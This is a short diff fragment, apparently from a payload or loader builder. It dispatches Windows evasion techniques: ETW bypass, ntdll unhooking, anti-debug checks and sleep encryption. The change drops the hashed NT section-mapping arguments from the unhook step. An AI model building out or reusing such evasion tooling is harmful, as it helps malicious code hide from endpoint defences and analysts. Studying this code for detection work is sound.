@@ -171,12 +171,7 @@ static void* _resolve_export(void* module, unsigned long hash_target) {
                 elif tech.name == "etw-bypass":
                     code.append(tech.gen_code(hashes.get("EtwEventWrite", 0)))
                 elif tech.name == "unhook-ntdll":
-                    code.append(tech.gen_code(
-                        self._hash("NtOpenSection"),
-                        self._hash("NtMapViewOfSection"),
-                        self._hash("NtUnmapViewOfSection"),
-                        self._hash("NtClose")
-                    ))
+                    code.append(tech.gen_code())
                 elif tech.name == "anti-debug":
                     code.append(tech.gen_code())
                 elif tech.name == "sleep-encrypt":
